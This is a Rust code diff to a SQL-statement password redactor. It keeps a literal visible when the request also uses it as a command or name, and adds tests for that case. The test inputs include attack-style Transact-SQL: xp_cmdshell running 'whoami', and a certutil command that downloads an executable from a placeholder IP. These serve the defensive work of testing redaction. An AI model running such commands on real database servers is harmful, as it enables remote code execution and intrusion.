@@ -401,6 +401,8 @@ pub fn password_argument(proc: &str, name: &str, position: usize) -> bool {
 #[derive(Clone)]
 pub struct Written {
     found: Found,
+    /// The literals the request writes as something else than a password.
+    other: HashSet<Vec<u8>>,
     dialect: Dialect,
     transact_sql: bool,
     max_tokens: usize,
@@ -418,8 +420,15 @@ impl Written {
     }
 
     fn read(dialect: Dialect, transact_sql: bool, statement: &[u8], max_tokens: usize) -> Self {
+        let found = find_written(statement, &dialect, transact_sql, max_tokens);
+        let mut other = HashSet::new();
+        // Only a text with a password, or a request that may bring one, has any use for them.
+        if transact_sql || !found.is_empty() {
+            other_literals(statement, &found, &dialect, max_tokens, &mut other);
+        }
         Self {
-            found: find_written(statement, &dialect, transact_sql, max_tokens),
+            found,
+            other,
             dialect,
             transact_sql,
             max_tokens,
@@ -427,12 +436,25 @@ impl Written {
     }
 
     /// Reads another text of the same request (a statement passed to a procedure, the longer
-    /// copy of a cut statement).
-    pub fn also_in(&mut self, statement: &[u8]) {
+    /// copy of a cut statement), and returns the variables it writes as a password.
+    pub fn also_in(&mut self, statement: &[u8]) -> Vec<String> {
         let found = find_written(statement, &self.dialect, self.transact_sql, self.max_tokens);
+        other_literals(
+            statement,
+            &found,
+            &self.dialect,
+            self.max_tokens,
+            &mut self.other,
+        );
+        let variables = found
+            .secrets
+            .iter()
+            .filter_map(|s| s.variable.clone())
+            .collect();
         for s in found.secrets {
             self.push(s);
         }
+        variables
     }
 
     /// Adds a password known from its place (a procedure argument).
@@ -476,7 +498,7 @@ impl Written {
     /// Gives the variables that stand for a password (`… password=@p`) their values:
     /// `lookup` returns the value of the parameter `name`. A variable without one is left
     /// out, unless its name is what was written.
-    pub fn resolve_variables(&mut self, lookup: impl Fn(&str) -> Option<String>) {
+    pub fn resolve_variables(&mut self, mut lookup: impl FnMut(&str) -> Option<String>) {
         // A variable is looked up once: a value can be large, and written many times.
         let mut looked_up = HashSet::new();
         let mut bytes = 0usize;
@@ -531,9 +553,13 @@ impl Written {
     }
 
     /// A text taken from the statement (a target, a file name), with the reported passwords
-    /// cut where it holds them.
+    /// cut where it holds them. A text that is a password whole is cut unless the request
+    /// also writes it as something else: a command or a name can be the same word.
     pub fn value<'a>(&self, value: &'a str, reported: &Reported) -> Cow<'a, str> {
-        if self.is_password(value) && reported.reports(value.as_bytes()) {
+        if self.is_password(value)
+            && !self.other.contains(value.as_bytes())
+            && reported.reports(value.as_bytes())
+        {
             return Cow::Borrowed(secrets::REDACTED);
         }
         let shown = self.statement(value, reported);
@@ -544,6 +570,27 @@ impl Written {
             shown
         } else {
             Cow::Owned(String::from_utf8_lossy(&cut).into_owned())
+        }
+    }
+}
+
+/// Adds the literals of `text` that are not where it writes a password to `out`.
+fn other_literals(
+    text: &[u8],
+    found: &Found,
+    dialect: &Dialect,
+    max_tokens: usize,
+    out: &mut HashSet<Vec<u8>>,
+) {
+    let mut at: Vec<&Range<usize>> = found.secrets.iter().flat_map(|s| &s.at).collect();
+    at.sort_unstable_by_key(|r| r.start);
+    for t in tokenize(text, dialect, max_tokens).tokens {
+        if !matches!(t.kind, TokenKind::String | TokenKind::Number) {
+            continue;
+        }
+        let next = at.partition_point(|r| r.start < t.span.start);
+        if at.get(next).is_none_or(|r| r.end > t.span.end) {
+            out.insert(t.value.into_bytes());
         }
     }
 }
@@ -1381,6 +1428,17 @@ mod tests {
             ),
             "EXEC sp_addlogin 'x', '<redacted>'; EXEC xp_cmdshell 'whoami'"
         );
+        // A text taken from the statement: cut when it can only be the password, kept when
+        // the request also writes it as something else.
+        assert_eq!(
+            written.value("cmdshell", &reports(&["cmdshell"])),
+            "<redacted>"
+        );
+        let both = Written::in_transact_sql(
+            b"EXEC sp_addlogin 'x', 'whoami'; EXEC xp_cmdshell 'whoami'",
+            100,
+        );
+        assert_eq!(both.value("whoami", &reports(&["whoami"])), "whoami");
         // Only the password of a URL inside a command line.
         let text = "xp_cmdshell 'certutil -f http://u:pw9x@198.51.100.15/Zx15.exe'";
         let written = Written::in_transact_sql(text.as_bytes(), 100);
